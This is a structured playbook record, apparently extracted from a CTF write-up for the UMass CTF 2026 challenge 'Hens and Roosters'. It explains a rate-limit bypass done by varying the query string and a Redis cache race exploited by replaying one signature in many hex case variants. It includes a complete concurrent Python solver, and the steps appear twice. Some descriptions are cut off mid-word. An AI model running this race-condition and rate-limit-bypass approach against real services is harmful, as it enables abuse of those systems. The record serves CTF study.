@@ -1,0 +1,235 @@
+{
+  "id": "umair-aziz025-ctf-writeups-c00873d20a23",
+  "technique_id": "TECH-78FBDF902BC613BE",
+  "name": "Hens and Roosters",
+  "category": "crypto",
+  "schema_category": "crypto",
+  "subcategory": "general",
+  "platform": "UMass CTF 2026",
+  "difficulty": "",
+  "os": "",
+  "services": [
+    "http",
+    "redis"
+  ],
+  "technologies": [
+    "Python",
+    "Redis"
+  ],
+  "description": "The service gives each visitor a random uid, tracks their stud balance in Redis, and only prints the flag when a user reaches 7 studs. The intended friction is twofold: a proxy rate limit that blocks repeated requests to the same URL, and a UOV signature scheme that appears to only allow two free stud increments. The actual break is a race condition in the backend plus a cache-key quirk: The proxy rate limit is keyed on the full URL, so adding a query string bypasses it. /buy and /work use Redis without atomic locking around the stud check, signature generation, and increment. /work caches signature lookups by the raw hex string, but verification only cares about the decoded bytes. That means the same valid signature can be replayed under many different hex string case variants, which defeats the per-signature cache. With one real signature and enough concurrent case variants, the same p",
+  "concept": "The service gives each visitor a random uid, tracks their stud balance in Redis, and only prints the flag when a user reaches 7 studs. The intended friction is twofold: a proxy rate limit that blocks repeated requests to the same URL, and a UOV signature scheme that appears to only allow two free stud increments. The actual break is a race condition in the backend plus a cache-key quirk: The proxy rate limit is keyed on the full URL, so adding a query string bypasses it. /buy and /work use Redis without atomic locking around the stud check, signature generation, and increment. /work caches signature lookups by the raw hex string, but verification only cares about the decoded bytes. That means the same valid signature can be replayed under many different hex string case variants, which defeats the per-signature cache. With one real signature and enough concurrent case variants, the same p",
+  "objective": "Reproduce the documented solution for Hens and Roosters and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Service Flow",
+    "Important Backend Bug",
+    "Solver Script",
+    "Result"
+  ],
+  "flag_method": {
+    "method": "<REDACTED_FLAG>",
+    "location": "Flag",
+    "format": "UMASS{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "umair-aziz025/CTF_WRITEUPS",
+    "url": "https://github.com/umair-aziz025/CTF_WRITEUPS/blob/6146a7dc24011d0b95b3d937eafbe2cd343c24d8/UMass%20CTF%202026/writeups/Hens%20and%20Roosters.md",
+    "author": "umair-aziz025",
+    "license": "not stated",
+    "path": "UMass CTF 2026/writeups/Hens and Roosters.md",
+    "commit": "6146a7dc24011d0b95b3d937eafbe2cd343c24d8",
+    "retrieved_at": "2026-11-25T17:01:35.921820+00:00",
+    "content_sha256": "a656495b8b52269da6f1f7cc91e5b155af9a589f5e6f5dd2a229c5889252e14b",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "e62494d28e54668535296c7e1437118b492435ce96266d176ba23729306c34ff",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 2,
+      "passed": 1,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: 'return' outside function (<step-2>, line 8)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/umair-aziz025/CTF_WRITEUPS/blob/6146a7dc24011d0b95b3d937eafbe2cd343c24d8/UMass%20CTF%202026/writeups/Hens%20and%20Roosters.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/umair-aziz025/CTF_WRITEUPS/blob/6146a7dc24011d0b95b3d937eafbe2cd343c24d8/UMass%20CTF%202026/writeups/Hens%20and%20Roosters.md"
+  ],
+  "source_repository": "umair-aziz025/CTF_WRITEUPS",
+  "author": "umair-aziz025",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/2 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T17:01:35.921881+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Hens and Roosters",
+      "general",
+      "UMass CTF 2026"
+    ],
+    "services": [
+      "http",
+      "redis"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "service-flow",
+      "phase": "analysis",
+      "title": "Service Flow",
+      "action": "The backend logic is simple: GET / generates a random 16-hex-character uid and stores it in Redis with 0 studs. GET /buy?uid=... returns a free signature when the user has 0 studs. POST /work verifies a signature for the current payload \"|\" and increments the stud count if the signature is valid. Once studs reaches 7, /buy prints the flag. The proxy configuration in proxy/haproxy.cfg is also important: Because it tracks the full URL, requests like /buy?uid=...&n=1, /buy?uid=...&n=2, etc. are tre\n\nDocumented artifact:\nstick-table type string len 2048 size 100k expire 20s store http_req_rate(20s)\nhttp-request track-sc0 url\nhttp-request deny deny_status 429 if { sc_http_req_rate(0) gt 1 }",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "haproxy",
+      "tool": "",
+      "expected": "returns a free signature when the user has 0 studs.",
+      "next_step": "Important Backend Bug",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "important-backend-bug",
+      "phase": "analysis",
+      "title": "Important Backend Bug",
+      "action": "The vulnerable part is in backend/app.py: The Redis cache key is the exact signature string, not the signature bytes. Since the signature parser accepts uppercase and lowercase hex, the same underlying signature can be replayed with different string encodings to evade the cache. That lets us submit many concurrent /work requests using the same real signature bytes, but different cache keys.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "value = r.get(str(sig))\nif value is None:\n    r.set(sig, b'-', ex=240)\n    verified = uov.verify(payload, sig_bytes)\n    if verified:\n        r.set(sig, payload, ex=240)\nelif value == b'-':\n    return \"The signature is still being processed, please send a request later!\"\nelse:\n    verified = value.decode() == payload\n\nif verified:\n    studs = r.incr(uid)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solver Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solver-script",
+      "phase": "exploitation",
+      "title": "Solver Script",
+      "action": "Perform the documented Solver Script step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport re\nimport socket\nimport threading\nimport requests\n\nBASE = \"http://{target_ip}\"\nHOST = \"{target_ip}\"\n\ndef get_uid():\n    text = requests.get(f\"{BASE}/?seed=1\", timeout=20).text\n    return re.search(r\"[0-9a-f]{16}\", text).group(0)\n\ndef get_free_sig(uid):\n    # Any query string bypasses the proxy's URL-based rate limit.\n    text = requests.get(f\"{BASE}/buy?uid={uid}&a=1\", timeout=240).text\n    match = re.search(r\"free signature: ([0-9a-f]+)\", text)\n    if not match:\n        raise RuntimeError(f\"failed to get signature: {text}\")\n    return match.group(1)\n\ndef make_case_variants(sig, count):\n    alpha_positions = [i for i, ch in enumerate(sig) if ch.isalpha()]\n    variants = []\n    for i in range(count):\n        chars = list(sig)\n        for bit in range(min(count, len(alpha_positions))):\n            pos = alpha_positions[bit]\n            chars[pos] = chars[pos].upper() if ((i >> bit) & 1) else chars[pos].lower()\n        variants.append(\"\".join(chars))\n    return list(dict.fromkeys(variants))\n\ndef send_work(uid, sig, idx):\n    body = f'{{\"uid\":\"{uid}\",\"sig\":\"{sig}\"}}'.encode()\n    req = (\n        f\"POST /work?v={idx} HTTP/1.1\\r\\n\"\n        f\"Host: {HOST}\\r\\n\"\n        f\"Content-Type: application/json\\r\\n\"\n        f\"Content-Length: {len(body)}\\r\\n\"\n        f\"Connection: close\\r\\n\\r\\n\"\n    ).encode() + body\n\n    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    sock.settimeout(60)\n    sock.connect((HOST, 80))\n    sock.sendall(req)\n\n    data = b\"\"\n    while True:\n        try:\n            chunk = sock.recv(8192)\n        except Exception:\n            break\n        if not chunk:\n            break\n        data += chunk\n    sock.close()\n    return data.decode(\"latin1\", errors=\"ignore\")\n\ndef main():\n    uid = get_uid()\n    sig = get_free_sig(uid)\n\n    variants = make_case_variants(sig, 12)\n    barrier = threading.Barrier(len(variants))\n    results = []\n    lock = threading.Lock()\n\n    def worker(i, variant):\n        barrier.wait()\n        resp = send_work(uid, variant, i)\n        with lock:\n            results.append(resp)\n\n    threads = [threading.Thread(target=worker, args=(i, variant)) for i, variant in enumerate(variants)]\n    for t in threads:\n        t.start()\n    for t in threads:\n        t.join()\n\n    final = requests.get(f\"{BASE}/buy?uid={uid}&check=1\", timeout=120).text\n    print(final)\n\n    for r in results:\n        if \"stud\" in r.lower():\n            print(r[:200])\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Result",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "result",
+      "phase": "analysis",
+      "title": "Result",
+      "action": "The final /buy response was:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "You have 6- wait, no, 7 studs! Here's your lego set: <REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "service-flow",
+      "phase": "analysis",
+      "title": "Service Flow",
+      "action": "The backend logic is simple: GET / generates a random 16-hex-character uid and stores it in Redis with 0 studs. GET /buy?uid=... returns a free signature when the user has 0 studs. POST /work verifies a signature for the current payload \"|\" and increments the stud count if the signature is valid. Once studs reaches 7, /buy prints the flag. The proxy configuration in proxy/haproxy.cfg is also important: Because it tracks the full URL, requests like /buy?uid=...&n=1, /buy?uid=...&n=2, etc. are tre\n\nDocumented artifact:\nstick-table type string len 2048 size 100k expire 20s store http_req_rate(20s)\nhttp-request track-sc0 url\nhttp-request deny deny_status 429 if { sc_http_req_rate(0) gt 1 }",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "haproxy",
+      "tool": "",
+      "expected": "returns a free signature when the user has 0 studs.",
+      "next_step": "Important Backend Bug",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "important-backend-bug",
+      "phase": "analysis",
+      "title": "Important Backend Bug",
+      "action": "The vulnerable part is in backend/app.py: The Redis cache key is the exact signature string, not the signature bytes. Since the signature parser accepts uppercase and lowercase hex, the same underlying signature can be replayed with different string encodings to evade the cache. That lets us submit many concurrent /work requests using the same real signature bytes, but different cache keys.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "value = r.get(str(sig))\nif value is None:\n    r.set(sig, b'-', ex=240)\n    verified = uov.verify(payload, sig_bytes)\n    if verified:\n        r.set(sig, payload, ex=240)\nelif value == b'-':\n    return \"The signature is still being processed, please send a request later!\"\nelse:\n    verified = value.decode() == payload\n\nif verified:\n    studs = r.incr(uid)",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solver Script",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solver-script",
+      "phase": "exploitation",
+      "title": "Solver Script",
+      "action": "Perform the documented Solver Script step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python3\nimport re\nimport socket\nimport threading\nimport requests\n\nBASE = \"http://{target_ip}\"\nHOST = \"{target_ip}\"\n\ndef get_uid():\n    text = requests.get(f\"{BASE}/?seed=1\", timeout=20).text\n    return re.search(r\"[0-9a-f]{16}\", text).group(0)\n\ndef get_free_sig(uid):\n    # Any query string bypasses the proxy's URL-based rate limit.\n    text = requests.get(f\"{BASE}/buy?uid={uid}&a=1\", timeout=240).text\n    match = re.search(r\"free signature: ([0-9a-f]+)\", text)\n    if not match:\n        raise RuntimeError(f\"failed to get signature: {text}\")\n    return match.group(1)\n\ndef make_case_variants(sig, count):\n    alpha_positions = [i for i, ch in enumerate(sig) if ch.isalpha()]\n    variants = []\n    for i in range(count):\n        chars = list(sig)\n        for bit in range(min(count, len(alpha_positions))):\n            pos = alpha_positions[bit]\n            chars[pos] = chars[pos].upper() if ((i >> bit) & 1) else chars[pos].lower()\n        variants.append(\"\".join(chars))\n    return list(dict.fromkeys(variants))\n\ndef send_work(uid, sig, idx):\n    body = f'{{\"uid\":\"{uid}\",\"sig\":\"{sig}\"}}'.encode()\n    req = (\n        f\"POST /work?v={idx} HTTP/1.1\\r\\n\"\n        f\"Host: {HOST}\\r\\n\"\n        f\"Content-Type: application/json\\r\\n\"\n        f\"Content-Length: {len(body)}\\r\\n\"\n        f\"Connection: close\\r\\n\\r\\n\"\n    ).encode() + body\n\n    sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    sock.settimeout(60)\n    sock.connect((HOST, 80))\n    sock.sendall(req)\n\n    data = b\"\"\n    while True:\n        try:\n            chunk = sock.recv(8192)\n        except Exception:\n            break\n        if not chunk:\n            break\n        data += chunk\n    sock.close()\n    return data.decode(\"latin1\", errors=\"ignore\")\n\ndef main():\n    uid = get_uid()\n    sig = get_free_sig(uid)\n\n    variants = make_case_variants(sig, 12)\n    barrier = threading.Barrier(len(variants))\n    results = []\n    lock = threading.Lock()\n\n    def worker(i, variant):\n        barrier.wait()\n        resp = send_work(uid, variant, i)\n        with lock:\n            results.append(resp)\n\n    threads = [threading.Thread(target=worker, args=(i, variant)) for i, variant in enumerate(variants)]\n    for t in threads:\n        t.start()\n    for t in threads:\n        t.join()\n\n    final = requests.get(f\"{BASE}/buy?uid={uid}&check=1\", timeout=120).text\n    print(final)\n\n    for r in results:\n        if \"stud\" in r.lower():\n            print(r[:200])\n\nif __name__ == \"__main__\":\n    main()",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Result",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "result",
+      "phase": "analysis",
+      "title": "Result",
+      "action": "The final /buy response was:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "You have 6- wait, no, 7 studs! Here's your lego set: <REDACTED_FLAG>",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T17:01:36.300303+00:00",
+  "updated_at": "2026-11-25T17:01:36.300324+00:00"
+}
